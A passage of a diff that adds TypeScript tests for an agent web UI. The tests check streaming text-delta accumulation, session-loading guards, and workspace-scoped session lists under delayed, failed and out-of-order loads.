+    /useEffect\(\s*\(\)\s*=>\s*\{[\s\S]{0,160}activeSessionIdRef\.current\s*=\s*activeSession/.test(hookSource),
+    false,
+    'activeSessionIdRef must be synced synchronously inside updateActiveSession / setActiveSessionSync only'
+  );
+  assert.equal(
+    /useEffect\(\s*\(\)\s*=>\s*\{[\s\S]{0,160}selectedWorkspaceRef\.current\s*=\s*selectedWorkspace\b/.test(hookSource),
+    false,
+    'selectedWorkspaceRef must be synced synchronously inside setSelectedWorkspaceSync only'
+  );
+
+  // Verify rapid sequential block_text_delta patches accumulate lossless text when applied synchronously
+  const baseSnap: ClientSessionSnapshot = {
+    sessionId: 'sess-stream-lossless',
+    cwd: 'D:/Projects/demo',
+    title: 'Stream test',
+    isRunning: true,
+    usage: null,
+    configOptions: [],
+    modes: null,
+    availableCommands: [],
+    messages: [
+      {
+        id: 'msg_a1',
+        role: 'assistant',
+        blocks: [{ id: 'blk_1', kind: 'text', text: '' }],
+      },
+    ],
+    pendingPermissions: [],
+    pendingElicitations: [],
+    lastError: null,
+  };
+
+  const chunks = [
+    '与第 ',
+    '5 节模块表保持完全一致。\n\n其余文档与元信息（[README.md](file:///D:/Projects/VibeCoding',
+    'Projects/Demo/agy-webui/README.md)、[SECURITY',
+    '.md](file:///D:/Projects/VibeCodingProjects/Demo/agy-webui/SECURITY.md)、',
+    '[manifest.webmanifest](file:///D:/Projects',
+    '/VibeCodingProjects/Demo/agy-webui/public/manifest.webmanifest)）均已核对无',
+    '遗漏。',
+  ];
+
+  let refCurrent: ClientSessionSnapshot = baseSnap;
+  for (const delta of chunks) {
+    refCurrent = applySessionDelta(refCurrent, {
+      kind: 'block_text_delta',
+      messageId: 'msg_a1',
+      blockId: 'blk_1',
+      blockKind: 'text',
+      delta,
+    });
+  }
+  const finalBlock = refCurrent.messages[0].blocks[0];
+  assert.equal(finalBlock.kind, 'text');
+  assert.equal(finalBlock.text, chunks.join(''));
+
+  // R49-01, R49-02 & R49-03: session-loading guards, draft unlock, and post-HTTP subscribe snapshots
+  assert.ok(hookSource.includes('const sessionLoadingRef = useRef(false);'));
+  assert.ok(hookSource.includes('if (sessionLoadingRef.current) {'));
+  // R49-03: startDraftSession MUST clear sessionLoadingSync(false) immediately when cancelling a slow history load
+  assert.match(
+    hookSource,
+    /const startDraftSession = useCallback\(\(\) => \{[\s\S]{0,220}setSessionLoadingSync\(false\);/
+  );
+  // R49-02: openSession & refreshBootstrap hash restore must NOT pass skipSnapshot: true on initial subscribe
+  const refreshBootSlice = hookSource.slice(
+    hookSource.indexOf('const refreshBootstrap = useCallback'),
+    hookSource.indexOf('// Initial auth check')
+  );
+  assert.equal(refreshBootSlice.includes('skipSnapshot: true'), false);
+  const openSessionSlice = hookSource.slice(
+    hookSource.indexOf('const openSession = useCallback'),
+    hookSource.indexOf('const syncActiveSession = useCallback')
+  );
+  assert.equal(openSessionSlice.includes('skipSnapshot: true'), false);
+
+  // R50-01, R50-02 & P2-01 (20261214_03): appearance auto-migration gated on appearanceSynced & non-optimistic; new-session first subscribe requests snapshot
+  const unauthSlice = hookSource.slice(
+    hookSource.indexOf('if (!authenticated) {'),
+    hookSource.indexOf('wsRef.current?.disconnect();', hookSource.indexOf('if (!authenticated) {'))
+  );
+  assert.ok(unauthSlice.includes('setAppearanceSynced(false);'));
+  assert.ok(unauthSlice.includes('setAppearanceSyncSeq(0);'));
+  assert.ok(unauthSlice.includes('setSessionsScope(null);'));
+  const createSessionSubSlice = hookSource.slice(
+    hookSource.indexOf('const snap = await api.createSession('),
+    hookSource.indexOf('if (showAllWorkspacesRef.current)', hookSource.indexOf('const snap = await api.createSession('))
+  );
+  assert.ok(createSessionSubSlice.includes("type: 'subscribe'"));
+  assert.equal(createSessionSubSlice.includes('skipSnapshot: true'), false);
+
+  // R49-01, R50-01 & P2-01: App wires submitDisabled={ui.sessionLoading} & non-optimistic appearance auto-migration keyed by appearanceSyncSeq
+  const appSource = await fs.readFile(path.resolve('client/App.tsx'), 'utf8');
+  assert.ok(appSource.includes('submitDisabled={ui.sessionLoading}'));
+  assert.ok(appSource.includes('shouldAutoMigrateLegacyWorkspaceAccents({'));
+  assert.ok(appSource.includes('appearanceSynced: ui.appearanceSynced'));
+  assert.ok(appSource.includes('ui.appearanceSyncSeq'));
+  assert.ok(appSource.includes('{ optimistic: false, allowLocalFallback: false }'));
+  const modalSource = await fs.readFile(path.resolve('client/components/AppearanceModal.tsx'), 'utf8');
+  assert.ok(modalSource.includes('buildRemoveWorkspaceAccentUpdater('));
+  // Workspace switch enters draft session and Sidebar renders per-workspace accent badges
+  const selectWsSlice = hookSource.slice(
+    hookSource.indexOf('const selectWorkspace = useCallback('),
+    hookSource.indexOf('const openSession = useCallback')
+  );
+  assert.ok(selectWsSlice.includes('setSelectedWorkspaceSync(nextPath)'));
+  assert.ok(selectWsSlice.includes('startDraftSession()'));
+  assert.ok(appSource.includes('workspaceAccents={activeAppearanceConfig.workspaceAccents}'));
+  assert.ok(appSource.includes('onSelectWorkspace={ui.selectWorkspace}'));
+  const sidebarSource = await fs.readFile(path.resolve('client/components/Sidebar.tsx'), 'utf8');
+  assert.ok(sidebarSource.includes('resolveWorkspaceAccentBindingKey(workspaceAccents, ws, workspaces)'));
+  assert.ok(sidebarSource.includes('专属色标：'));
+
+  // P2-01 (20261214_06): Workspace switch in「当前项目」MUST clear stale sessions & guard visibleSessions
+  // across delayed loads, HTTP 500 failures, and rapid sequential switches while preserving「全部项目」.
+  assert.equal(isSameWorkspacePath('D:/A/web', 'd:\\a\\web\\'), true);
+  assert.equal(isSameWorkspacePath('/D:/A/web', 'D:/A/web'), true);
+  assert.equal(isSameWorkspacePath('D:/A/web', 'D:/B/web'), false);
+  assert.equal(isSameWorkspacePath('/work/App', '/work/app'), false);
+
+  const makeSummary = (sessionId: string, cwd: string, workspaceName: string): SessionSummary => ({
+    sessionId,
+    cwd,
+    normalizedCwd: cwd.replace(/\\/g, '/').toLowerCase(),
+    workspaceName,
+    title: `Session ${sessionId}`,
+    updatedAt: '2026-12-14T04:00:00.000Z',
+    isTrustedWorkspace: true,
+    isRunning: false,
+    pendingPermissionCount: 0,
+    pendingElicitationCount: 0,
+  });
+
+  const sessA = makeSummary('sess-a', 'D:/A/web', 'web');
+  const sessB = makeSummary('sess-b', 'D:/B/web', 'web');
+  const sessC = makeSummary('sess-c', 'D:/C/docs', 'docs');
+
+  // Scope guard blocks stale A list immediately when switching to same-name B or different-name C
+  assert.deepEqual(
+    resolveVisibleSessions([sessA], { all: false, workspace: 'D:/A/web' }, { selectedWorkspace: 'D:/B/web', showAllWorkspaces: false }),
+    []
+  );
+  assert.deepEqual(
+    resolveVisibleSessions([sessA], null, { selectedWorkspace: 'D:/C/docs', showAllWorkspaces: false }),
+    []
+  );
+  assert.deepEqual(
+    resolveVisibleSessions([sessA], { all: false, workspace: 'D:/A/web' }, { selectedWorkspace: 'd:\\a\\web', showAllWorkspaces: false }),
+    [sessA]
+  );
+  // 「全部项目」preserves cross-workspace list even as selectedWorkspace changes
+  assert.deepEqual(
+    resolveVisibleSessions([sessA, sessB, sessC], { all: true, workspace: '' }, { selectedWorkspace: 'D:/B/web', showAllWorkspaces: true }),
+    [sessA, sessB, sessC]
+  );
+  // Switching「全部项目」->「当前项目」immediately keeps only target workspace sessions
+  assert.deepEqual(
+    resolveVisibleSessions([sessA, sessB, sessC], { all: true, workspace: '' }, { selectedWorkspace: 'D:/B/web', showAllWorkspaces: false }),
+    [sessB]
+  );
+  assert.deepEqual(
+    filterSessionsForWorkspaceScope([sessA, sessB, sessC], { selectedWorkspace: 'D:/C/docs', showAllWorkspaces: false }),
+    [sessC]
+  );
+
+  // Full delayed / failed / rapid-switch state machine matching useAgyWebUI.ts
+  let simSelectedWs = 'D:/A/web';
+  let simShowAll = false;
+  let simSessions: SessionSummary[] = [sessA];
+  let simScope: SessionsListScope | null = { all: false, workspace: 'D:/A/web' };
+  let simLoading = false;
+  let simReqId = 0;
+
+  const getSimVisible = () =>
+    resolveVisibleSessions(simSessions, simScope, {
+      selectedWorkspace: simSelectedWs,
+      showAllWorkspaces: simShowAll,
+    });
+
+  const simSwitchWorkspace = (nextWs: string) => {
+    const prev = simSelectedWs;
+    simSelectedWs = nextWs;
+    if (nextWs !== prev) {
+      simReqId += 1;
+      if (!simShowAll && (!nextWs || !prev || !isSameWorkspacePath(nextWs, prev))) {
+        simSessions = [];
+        simScope = null;
+        simLoading = Boolean(nextWs);
+      }
+    }
+  };
+
+  const simToggleShowAll = (nextAll: boolean) => {
+    if (nextAll !== simShowAll) {
+      simShowAll = nextAll;
+      simReqId += 1;
+      if (!nextAll) {
+        simSessions = filterSessionsForWorkspaceScope(simSessions, {
+          selectedWorkspace: simSelectedWs,
+          showAllWorkspaces: false,
+        });
+        simScope = simSelectedWs ? { all: false, workspace: simSelectedWs } : null;
+        if (simSessions.length === 0) simLoading = Boolean(simSelectedWs);
+      }
+    }
+  };
+
+  const simRefresh = async (
+    workspace: string,
+    all: boolean,
+    fetcher: () => Promise<SessionSummary[]>
+  ) => {
+    if (simShowAll !== all) return;
+    if (!all && simSelectedWs && workspace !== simSelectedWs) return;
+    const reqId = ++simReqId;
+    simLoading = true;
+    try {
+      const list = await fetcher();
+      if (simReqId !== reqId) return;
+      if (simShowAll !== all) return;
+      if (!all && simSelectedWs && workspace !== simSelectedWs) return;
+      simSessions = list;
+      simScope = { all, workspace: all ? '' : workspace };
+    } catch {
+      if (simReqId !== reqId) return;
+    } finally {
+      if (simReqId === reqId) simLoading = false;
+    }
+  };
+
+  // 1) Delayed + HTTP 500 on D:/A/web -> D:/B/web: neither Sidebar nor draft Recent Sessions shows A
+  let rejectB!: (err: Error) => void;
+  simSwitchWorkspace('D:/B/web');
+  assert.deepEqual(getSimVisible(), [], 'Stale A sessions must clear immediately on switch to B');
+  assert.equal(simLoading, true);
+  const loadB500 = simRefresh(
+    'D:/B/web',
+    false,
+    () =>
+      new Promise<SessionSummary[]>((_resolve, reject) => {
+        rejectB = reject;
+      })
+  );
+  assert.deepEqual(getSimVisible(), [], 'Pending B list must never expose A sessions');
+  rejectB(new ApiError('Internal Server Error', 500));
+  await loadB500;
+  assert.equal(simLoading, false);
+  assert.deepEqual(getSimVisible(), [], 'HTTP 500 on B list must leave empty list instead of A sessions');
+
+  // 2) Rapid sequential switches D:/A/web -> D:/B/web -> D:/C/docs with out-of-order delayed responses
+  simSwitchWorkspace('D:/A/web');
+  await simRefresh('D:/A/web', false, async () => [sessA]);
+  assert.deepEqual(getSimVisible(), [sessA]);
+
+  let resolveSlowB!: (list: SessionSummary[]) => void;
+  let resolveSlowC!: (list: SessionSummary[]) => void;
+  simSwitchWorkspace('D:/B/web');
+  const slowB = simRefresh(
+    'D:/B/web',
+    false,
+    () =>
+      new Promise<SessionSummary[]>((resolve) => {
+        resolveSlowB = resolve;
+      })
+  );
+  assert.deepEqual(getSimVisible(), []);
+
+  simSwitchWorkspace('D:/C/docs');
+  const slowC = simRefresh(
+    'D:/C/docs',
+    false,
+    () =>
+      new Promise<SessionSummary[]>((resolve) => {
+        resolveSlowC = resolve;
+      })
+  );
+  assert.deepEqual(getSimVisible(), []);
+
+  // Out-of-order late B response MUST be dropped and never surface under C
+  resolveSlowB([sessB]);
+  await slowB;
+  assert.deepEqual(getSimVisible(), []);
+  assert.equal(simLoading, true);
+
+  resolveSlowC([sessC]);
+  await slowC;
+  assert.equal(simLoading, false);
+  assert.deepEqual(getSimVisible(), [sessC]);
+
+  // 3) 「全部项目」preserves cross-workspace list across switches, and toggling back to「当前项目」strips other workspaces even on 500
+  simToggleShowAll(true);
+  await simRefresh('D:/C/docs', true, async () => [sessA, sessB, sessC]);
+  assert.deepEqual(getSimVisible(), [sessA, sessB, sessC]);
+  simSwitchWorkspace('D:/B/web');
+  assert.deepEqual(getSimVisible(), [sessA, sessB, sessC]);
+  simToggleShowAll(false);
+  assert.deepEqual(getSimVisible(), [sessB]);
+  await simRefresh('D:/B/web', false, async () => {
+    throw new ApiError('Internal Server Error', 500);
+  });
+  assert.deepEqual(getSimVisible(), [sessB]);
+
+  // Source contract checks for useAgyWebUI.ts scope handling
+  assert.ok(hookSource.includes('const [sessionsScope, setSessionsScope] = useState<SessionsListScope | null>(null);'));
+  assert.ok(hookSource.includes('resolveVisibleSessions(sessions, sessionsScope, {'));
+  assert.ok(hookSource.includes('sessions: visibleSessions,'));
+  const setWsSlice = hookSource.slice(
+    hookSource.indexOf('const setSelectedWorkspaceSync = useCallback('),
+    hookSource.indexOf('const setShowAllWorkspacesSessionsSync = useCallback(')
+  );
+  assert.ok(setWsSlice.includes('setSessions([]);'));
+  assert.ok(setWsSlice.includes('setSessionsScope(null);'));
+
+  const composerSource = await fs.readFile(path.resolve('client/components/Composer.tsx'), 'utf8');
+  assert.ok(composerSource.includes('if (disabled || submitDisabled || sending) return;'));
+  assert.ok(composerSource.includes('disabled={disabled || submitDisabled || sending || (!text.trim() && attachments.length === 0)}'));
+  assert.ok(composerSource.includes("disabled={disabled || sending || (submitDisabled && effectiveMode === 'send')}"));
 });
